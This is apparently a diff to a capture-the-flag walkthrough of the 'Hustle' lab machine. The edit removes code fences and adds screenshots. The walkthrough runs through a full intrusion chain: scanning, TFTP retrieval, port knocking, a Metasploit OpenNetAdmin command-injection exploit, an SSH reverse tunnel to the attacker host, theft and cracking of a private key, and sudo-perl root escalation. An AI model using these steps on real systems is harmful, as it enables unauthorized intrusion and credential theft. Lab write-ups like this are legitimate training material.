@@ -70,17 +70,15 @@ The objective was to identify exposed UDP services, retrieve and analyze a confi
 
 Started with a network protocol scan to identify available protocols on the target.
 
-```bash
 nmap -sO 10.0.0.162
-```
+<img width="2560" height="1600" alt="Screenshot 2026-11-13 160407" src="https://github.com/user-attachments/assets/2287223e-e880-4e2c-ab43-ea4513989742" />
 
 The scan identified ICMP and UDP as open protocols, while TCP and other protocols were closed or filtered.
 
 Performed a UDP scan against the top 100 ports:
 
-```bash
 nmap -sU 10.0.0.162 --top-port 100
-```
+<img width="1272" height="516" alt="Screenshot 2026-11-14 123114" src="https://github.com/user-attachments/assets/c84e2341-708b-4023-a5ba-b19e79299ed1" />
 
 Important findings:
 
@@ -95,9 +93,8 @@ Port 69 was identified as an interesting service for further enumeration.
 
 Enumerated the TFTP service using an Nmap NSE script:
 
-```bash
 sudo nmap -sU -p 69 --script tftp-enum 10.0.0.162
-```
+<img width="1338" height="626" alt="Screenshot 2026-11-13 160930" src="https://github.com/user-attachments/assets/e95877d0-ff39-40f3-90a6-39bdc44d4be7" />
 
 Finding:
 
@@ -106,41 +103,34 @@ Finding:
 
 Connected to the TFTP service:
 
-```bash
 tftp 10.0.0.162
-```
+<img width="2560" height="1600" alt="Screenshot 2026-11-13 160528" src="https://github.com/user-attachments/assets/5d586dfe-0968-48c5-abda-340aa6929511" />
 
 Retrieved the configuration file:
 
-```bash
 get config.txt
-```
 
 ### 3. Brainfuck Code Analysis
 
 Read the downloaded configuration file:
 
-```bash
 cat config.txt
-```
+<img width="2560" height="759" alt="image" src="https://github.com/user-attachments/assets/88318b2d-8280-484d-ab77-981f96126e47" />
 
 The file contained a sequence of symbols rather than readable text.
 
 Further analysis revealed that the content was written in Brainfuck, an esoteric programming language.
 
 Used an AI tool to trace the Brainfuck program and determine its output.
+<img width="2560" height="1600" alt="Screenshot 2026-11-13 160855" src="https://github.com/user-attachments/assets/208ae8f6-433a-4545-8f49-d04287642a7e" />
 
 Program output:
 
-```text
 700080009000
-```
 
 Dividing the output into groups revealed the following sequence:
 
-```text
 7000 8000 9000
-```
 
 This was identified as a port-knocking sequence.
 
@@ -148,15 +138,12 @@ This was identified as a port-knocking sequence.
 
 Executed the discovered port-knocking sequence against the target:
 
-```bash
 knock 10.0.0.162 7000 8000 9000
-```
 
 After completing the sequence, performed another TCP port scan:
 
-```bash
 nmap -Pn -p- --min-rate 1000 10.0.0.162
-```
+<img width="1600" height="610" alt="Screenshot 2026-11-13 161229" src="https://github.com/user-attachments/assets/26bcf15f-ddb7-4e40-8604-099ec3b1d534" />
 
 Finding:
 
@@ -167,29 +154,24 @@ Finding:
 
 Accessed the web application through the browser:
 
-```text
 http://10.0.0.162
-```
+<img width="2560" height="1600" alt="Screenshot 2026-11-14 122842" src="https://github.com/user-attachments/assets/098cf55c-b42e-4d35-9d53-4a6ccb6ed5bf" />
 
 The webpage was identified as OpenNetAdmin.
 
 Further enumeration identified the application directory:
 
-```text
 /ona/
-```
+<img width="1205" height="311" alt="Screenshot 2026-12-15 161207" src="https://github.com/user-attachments/assets/f304f9bb-7da8-4456-b542-c0cf85015ef5" />
 
 Accessed the application:
 
-```text
 http://10.0.0.162/ona/
-```
+<img width="2558" height="1434" alt="Screenshot 2026-11-13 183425" src="https://github.com/user-attachments/assets/149e85f9-f4ce-4304-acf9-7a2ec5ca23ce" />
 
 Identified application version:
 
-```text
 OpenNetAdmin 18.1.1
-```
 
 The identified version was associated with an unauthenticated command injection vulnerability.
 
@@ -199,26 +181,22 @@ Searched the Metasploit Framework for a suitable OpenNetAdmin exploit.
 
 Identified the following module:
 
-```text
 exploit/unix/webapp/opennetadmin_ping_cmd_injection
-```
 
 Selected the module:
 
-```bash
 msfconsole
-```
+<img width="2560" height="1600" alt="Screenshot 2026-11-14 122956" src="https://github.com/user-attachments/assets/4d9abd4e-cbbb-4915-bea0-db1a0a0d8ca4" />
 
-```text
 search opennetadmin
 use exploit/unix/webapp/opennetadmin_ping_cmd_injection
-```
 
 Configured the required target and callback options, including:
 
 - LHOST – Attacker machine IP
 - RHOSTS – Target IP
 - TARGETURI – OpenNetAdmin application path
+<img width="2560" height="1600" alt="Screenshot 2026-11-14 123058" src="https://github.com/user-attachments/assets/485b8f69-55b7-482a-b931-e5db3598d9b6" />
 
 Executed the exploit in the authorized lab environment.
 
@@ -232,21 +210,16 @@ Finding:
 
 Converted the Meterpreter session into a regular shell:
 
-```bash
 shell
-```
 
 Upgraded the shell to a fully interactive TTY using Python:
 
-```bash
 python3 -c 'import pty; pty.spawn("/bin/bash")'
-```
+<img width="2560" height="1600" alt="Screenshot 2026-11-14 105135" src="https://github.com/user-attachments/assets/6ac79eda-92f6-4422-ab02-3725740e74ce" />
 
 Configured the terminal:
 
-```bash
 export TERM=xterm
-```
 
 This provided a more interactive shell for further enumeration.
 
@@ -254,9 +227,8 @@ This provided a more interactive shell for further enumeration.
 
 Enumerated locally running services on the compromised target:
 
-```bash
 netstat -tulnp
-```
+<img width="2158" height="806" alt="Screenshot 2026-11-14 105343" src="https://github.com/user-attachments/assets/78a83a1b-8bdb-4dfe-93b7-268e15cf2a9c" />
 
 Finding:
 
@@ -272,9 +244,8 @@ Configured SSH remote port forwarding from the compromised target to the Kali ma
 
 Executed the following command from the target:
 
-```bash
 ssh -R 222:127.0.0.1:22 kali@10.0.0.68
-```
+<img width="2560" height="1600" alt="Screenshot 2026-11-14 105627" src="https://github.com/user-attachments/assets/400bcc99-be10-4ce9-b750-1a3d84e6281d" />
 
 Here:
 
@@ -286,9 +257,8 @@ After establishing the connection, the internal SSH service became accessible th
 
 Verified the forwarded port:
 
-```bash
 nmap 127.0.0.1
-```
+<img width="1206" height="548" alt="Screenshot 2026-12-15 161818" src="https://github.com/user-attachments/assets/b701f157-557c-4e0b-8103-8c17f9b66177" />
 
 Finding:
 
@@ -301,15 +271,15 @@ Used LinPEAS to identify possible privilege escalation opportunities.
 
 Transferred `linpeas.sh` to the target and provided execute permissions:
 
-```bash
+<img width="1152" height="376" alt="Screenshot 2026-11-14 124613" src="https://github.com/user-attachments/assets/77fc8ed1-d0ce-4c1a-a4b0-1612bb895ffc" />
+
 chmod +x linpeas.sh
-```
+
+<img width="2556" height="1136" alt="Screenshot 2026-11-14 121533" src="https://github.com/user-attachments/assets/6bdd5b75-04e7-4cd0-be75-08b1bbaa9581" />
 
 Executed the script:
 
-```bash
 ./linpeas.sh
-```
 
 Finding:
 
@@ -317,17 +287,22 @@ Finding:
 - Identified an SSH private key belonging to the chris user.
 - Located the private key in the user's SSH directory.
 
+<img width="1098" height="1084" alt="Screenshot 2026-11-14 121354" src="https://github.com/user-attachments/assets/9f8c7aba-e87a-4a56-a983-a710a7fd8211" />
+
 The private key was copied to the Kali machine for further analysis.
+
+<img width="2560" height="1600" alt="Screenshot 2026-11-14 123453" src="https://github.com/user-attachments/assets/3d9b232f-c8ca-4087-89fc-a6571565817c" />
 
 ### 11. SSH Private Key Analysis
 
 Inspected the extracted SSH private key.
 
+
 Used the following command to verify whether the key required a passphrase:
 
-```bash
 ssh-keygen -y -f chris
-```
+
+<img width="1534" height="596" alt="Screenshot 2026-11-14 123517" src="https://github.com/user-attachments/assets/87e03568-71a7-435a-bf17-93d41a5f19df" />
 
 Finding:
 
@@ -338,15 +313,13 @@ Finding:
 
 Used ssh2john to extract the private key hash:
 
-```bash
 ssh2john chris > chris_hash.txt
-```
+
+<img width="2560" height="1600" alt="Screenshot 2026-11-14 121624" src="https://github.com/user-attachments/assets/8eb57c73-83b0-41ef-a3bc-7f63e9c5117d" />
 
 The extracted hash was saved in:
 
-```text
 chris_hash.txt
-```
 
 This hash was used for authorized password auditing.
 
@@ -354,17 +327,15 @@ This hash was used for authorized password auditing.
 
 Used John the Ripper with the RockYou wordlist:
 
-```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt chris_hash.txt
-```
+
+<img width="2560" height="652" alt="Screenshot 2026-11-14 121643" src="https://github.com/user-attachments/assets/31e7b6a8-a1c0-4cfb-8c70-809d252b9304" />
 
 Finding:
 
 Successfully recovered the SSH private key passphrase:
 
-```text
 passw0rd
-```
 
 The recovered passphrase allowed the private key to be used for SSH authentication.
 
@@ -372,31 +343,25 @@ The recovered passphrase allowed the private key to be used for SSH authenticati
 
 Used the extracted private key and recovered passphrase to establish an SSH connection through the forwarded port.
 
-```bash
 ssh -i chris -p 222 chris@10.0.0.162
-```
+
+<img width="2560" height="560" alt="Screenshot 2026-11-14 121654" src="https://github.com/user-attachments/assets/d613fdab-e2c1-4be0-bad1-d41118b6a02c" />
 
 Successfully obtained SSH access as:
 
-```text
 chris
-```
 
 ### 15. Sudo Privilege Enumeration
 
 Investigated the sudo privileges available to the chris user:
 
-```bash
 sudo -l
-```
 
 Finding:
 
 The chris user was permitted to execute the following command with root privileges without requiring a password:
 
-```text
 (root) NOPASSWD: /usr/bin/perl
-```
 
 This identified a potentially dangerous sudo misconfiguration because Perl can execute system commands.
 
@@ -406,9 +371,9 @@ Analyzed the security impact of unrestricted root-level Perl execution.
 
 Executed the following command:
 
-```bash
 sudo perl -e 'exec "/bin/sh"'
-```
+
+<img width="1200" height="230" alt="Screenshot 2026-12-15 162503" src="https://github.com/user-attachments/assets/95a7f273-1357-4634-9b8c-908c33e818c5" />
 
 The command spawned a shell with root privileges.
 
@@ -416,15 +381,11 @@ The command spawned a shell with root privileges.
 
 Verified the effective user identity:
 
-```bash
 whoami
-```
 
 Output:
 
-```text
 root
-```
 
 Successfully obtained root-level access to the Hustle machine.
 
@@ -432,21 +393,17 @@ Successfully obtained root-level access to the Hustle machine.
 
 Navigated to the root user's directory:
 
-```bash
 cd /root
-```
 
 Listed the available files:
 
-```bash
 ls
-```
 
 Retrieved the final flag:
 
-```bash
 cat flag.txt
-```
+
+<img width="1330" height="310" alt="Screenshot 2026-11-14 122212" src="https://github.com/user-attachments/assets/fa39479a-0e40-4e32-adbd-47ecfa763a38" />
 
 **Final Flag:**
 
